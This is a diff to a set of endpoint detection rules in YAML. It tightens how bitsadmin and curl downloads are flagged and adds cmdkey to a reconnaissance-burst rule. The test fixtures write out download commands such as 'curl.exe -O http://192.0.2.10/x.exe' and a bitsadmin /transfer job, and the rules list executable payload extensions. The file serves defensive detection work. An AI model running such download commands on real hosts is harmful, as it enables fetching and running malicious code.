@@ -123,7 +123,11 @@ hives:
                 - {op: matches, path: event/COMMAND_LINE, re: '(?i)[-/](urlcache|verifyctl)\b.*https?://'}
             - op: and
               rules:
-                - {op: matches, path: event/FILE_PATH, re: '(?i)\\(curl|bitsadmin)\.exe$'}
+                - {op: matches, path: event/FILE_PATH, re: '(?i)\\bitsadmin\.exe$'}
+                - {op: matches, path: event/COMMAND_LINE, re: '(?i)/(transfer|addfile)\b.*https?://'}
+            - op: and
+              rules:
+                - {op: matches, path: event/FILE_PATH, re: '(?i)\\curl\.exe$'}
                 - {op: matches, path: event/COMMAND_LINE, re: '(?i)https?://'}
                 - {op: matches, path: event/COMMAND_LINE, re: '(?i)(\\(appdata|temp|downloads|programdata|users\\public)\\[^"]*|https?://[^\s"/]+/[^\s"]*)\.(exe|dll|ps1|vbs|js|hta|bat|cmd|scr|msi)\b'}
         respond:
@@ -139,8 +143,12 @@ hives:
                 routing: {event_type: NEW_PROCESS}
             - - event: {FILE_PATH: 'C:\Windows\System32\curl.exe', COMMAND_LINE: 'curl.exe -O http://192.0.2.10/x.exe'}
                 routing: {event_type: NEW_PROCESS}
+            - - event: {FILE_PATH: 'C:\Windows\System32\bitsadmin.exe', COMMAND_LINE: 'bitsadmin /transfer job1 /Priority HIGH https://192.0.2.10/a.txt C:\a.txt'}
+                routing: {event_type: NEW_PROCESS}
           non_match:
             - - event: {FILE_PATH: 'C:\Windows\System32\certutil.exe', COMMAND_LINE: 'certutil -hashfile C:\a.txt SHA256'}
+                routing: {event_type: NEW_PROCESS}
+            - - event: {FILE_PATH: 'C:\Windows\System32\bitsadmin.exe', COMMAND_LINE: 'bitsadmin /list /allusers'}
                 routing: {event_type: NEW_PROCESS}
             - - event: {FILE_PATH: 'C:\Windows\System32\curl.exe', COMMAND_LINE: '"C:\Windows\System32\curl.exe" -o C:\Users\a\AppData\Local\Temp\r.txt http://192.0.2.10/r.txt'}
                 routing: {event_type: NEW_PROCESS}
@@ -156,7 +164,7 @@ hives:
             event: NEW_PROCESS
             op: matches
             path: event/FILE_PATH
-            re: '(?i)\\(whoami|net|ipconfig|nltest|systeminfo|tasklist|quser|arp|route|netstat|dsquery)\.exe$'
+            re: '(?i)\\(whoami|net|ipconfig|nltest|systeminfo|tasklist|quser|arp|route|netstat|dsquery|cmdkey)\.exe$'
             count: 4
             within: 60
         respond:
